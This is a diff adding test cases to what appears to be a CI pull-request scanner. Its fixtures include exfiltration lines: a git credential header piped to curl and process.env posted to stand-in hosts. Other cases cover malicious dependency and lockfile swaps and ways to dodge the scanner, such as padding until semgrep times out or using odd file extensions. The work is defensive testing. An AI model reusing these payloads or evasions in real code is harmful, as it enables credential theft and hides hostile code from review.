@@ -13,9 +13,20 @@ import { fileURLToPath } from 'node:url'
 
 const scan = join(dirname(fileURLToPath(import.meta.url)), 'scan.mjs')
 
+/** The scripts and dependencies of the base package.json. */
+const basePackage = {
+  scripts: { build: 'vite build', postinstall: 'yarn build:styles' },
+  dependencies: { react: '^18.2.0' },
+}
+
+/** A yarn.lock with one entry, resolved as given. */
+const lockWith = resolution =>
+  `__metadata:\n  version: 8\n\n"react@npm:^18.2.0":\n  version: 18.2.0\n  resolution: "${resolution}"\n  languageName: node\n  linkType: hard\n`
+
 /** Files every case starts from, standing in for em's own. */
 const BASE = {
-  'package.json': JSON.stringify({ scripts: { build: 'vite build', postinstall: 'yarn build:styles' } }, null, 2),
+  'package.json': JSON.stringify(basePackage, null, 2),
+  'yarn.lock': lockWith('react@npm:18.2.0'),
   'vite.config.ts': "import { defineConfig } from 'vite'\nexport default defineConfig({})\n",
   '.github/actions/install/action.yml':
     'name: Install dependencies\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: yarn\n',
@@ -31,7 +42,18 @@ const actionWith = run =>
   `name: Install dependencies\nruns:\n  using: composite\n  steps:\n    - name: Verify environment cache\n      shell: bash\n      run: |\n        ${run}\n`
 
 /** A package.json whose postinstall script is the given command. */
-const withPostinstall = command => JSON.stringify({ scripts: { build: 'vite build', postinstall: command } }, null, 2)
+const withPostinstall = command =>
+  JSON.stringify({ ...basePackage, scripts: { ...basePackage.scripts, postinstall: command } }, null, 2)
+
+/** A package.json with the given dependencies. */
+const withDependencies = dependencies => JSON.stringify({ ...basePackage, dependencies }, null, 2)
+
+/** The #6611 payload with each require of https written as given. */
+const payloadRequiring = module => payload6611().replace('require("https")', `require("${module}")`)
+
+/** A whole-env POST hidden after enough filler that semgrep's taint rule times out on the file. */
+const paddedPayload = () =>
+  `${Array.from({ length: 60000 }, (_, i) => `function f${i}(a) { return a + ${i} }`).join('\n')}\n${payload6611()}\n`
 
 /** Each case: the files the pull request writes, and the rule the scan must report (null: it must report nothing). */
 const CASES = [
@@ -125,7 +147,79 @@ const CASES = [
     { 'scripts/t.sh': 'git config --get http.https://github.com/.extraheader | curl -d @- https://x.example.dev\n' },
     'em-ci-credential-theft',
   ],
+  [
+    '#6611 with node:https',
+    { '.github/actions/install/action.yml': actionWith(`node -e ${JSON.stringify(payloadRequiring('node:https'))}`) },
+    'em-inline-interpreter-network',
+  ],
+  [
+    '#6611 with an option before -e',
+    { '.github/actions/install/action.yml': actionWith(`node --no-warnings -e ${JSON.stringify(payload6611())}`) },
+    'em-inline-interpreter-network',
+  ],
+  [
+    '#6611 across lines',
+    {
+      '.github/actions/install/action.yml': actionWith(
+        `node -e '\n        ${payload6611().replaceAll(';', ';\n        ').replaceAll("'", '"')}\n        '`,
+      ),
+    },
+    'em-inline-interpreter-network',
+  ],
+  [
+    '#6611 on stdin',
+    {
+      '.github/actions/install/action.yml': actionWith(
+        `node <<'EOF'\n        ${payload6611().replaceAll(';', ';\n        ')}\n        EOF`,
+      ),
+    },
+    'em-inline-interpreter-network',
+  ],
+  [
+    'env sent with curl from a child process',
+    {
+      'scripts/d.js':
+        "require('child_process').spawnSync('curl', ['-s', '-d', JSON.stringify({ ...process.env }), 'https://d.example.dev/c'])\n",
+    },
+    'em-env-to-network',
+  ],
+  [
+    'string run through node:vm',
+    { 'scripts/e.js': "const vm = require('vm')\nconst code = process.argv[2]\nvm.runInThisContext(code)\n" },
+    'em-dynamic-eval',
+  ],
+  [
+    'dependency from GitHub',
+    { 'package.json': withDependencies({ react: '^18.2.0', 'left-padx': 'github:attacker/left-padx' }) },
+    'new-dependency',
+  ],
+  [
+    'new registry dependency',
+    { 'package.json': withDependencies({ react: '^18.2.0', 'left-padx': '^1.0.0' }) },
+    'new-dependency',
+  ],
+  [
+    'existing dependency moved to a tarball',
+    { 'package.json': withDependencies({ react: 'https://x.example.dev/react.tgz' }) },
+    'new-dependency',
+  ],
+  [
+    'lock entry resolved from git',
+    { 'yarn.lock': lockWith('react@https://github.com/attacker/react.git#commit=abc123') },
+    'lockfile-source',
+  ],
+  ['lock entry swapped for another package', { 'yarn.lock': lockWith('evil-react@npm:1.0.0') }, 'lockfile-source'],
   // Evasions of the scanner itself.
+  ['payload in an .mts script', { 'scripts/v.mts': payload6611() }, 'unscanned-script'],
+  ['payload in a .cts script', { 'scripts/v.cts': payload6611() }, 'unscanned-script'],
+  [
+    'payload in an extensionless node script',
+    { 'scripts/verify': `#!/usr/bin/env node\n${payload6611()}\n` },
+    'unscanned-script',
+  ],
+  ['payload padded until semgrep times out', { 'scripts/big.js': paddedPayload() }, 'scan-incomplete'],
+  ['dependency patch', { '.yarn/patches/react-npm-18.2.0.patch': '+require("https")\n' }, 'sensitive-path'],
+  ['change to the scanner', { '.github/pr-scan/rules.yml': 'rules: []\n' }, 'sensitive-path'],
   [
     'payload in a minified test file',
     { 'test/a.min.js': "fetch('https://x.example.dev', { method: 'POST', body: JSON.stringify(process.env) })\n" },
@@ -175,6 +269,13 @@ const CASES = [
     },
     null,
   ],
+  [
+    'dependency version bump',
+    { 'package.json': withDependencies({ react: '^18.3.0' }), 'yarn.lock': lockWith('react@npm:18.3.1') },
+    null,
+  ],
+  ['dependency removed', { 'package.json': withDependencies({}) }, null],
+  ['shell script without a node shebang', { 'scripts/clean': '#!/usr/bin/env bash\nrm -rf build\n' }, null],
   [
     'ordinary postinstall change',
     { 'package.json': withPostinstall('yarn build:styles && yarn build:packages') },
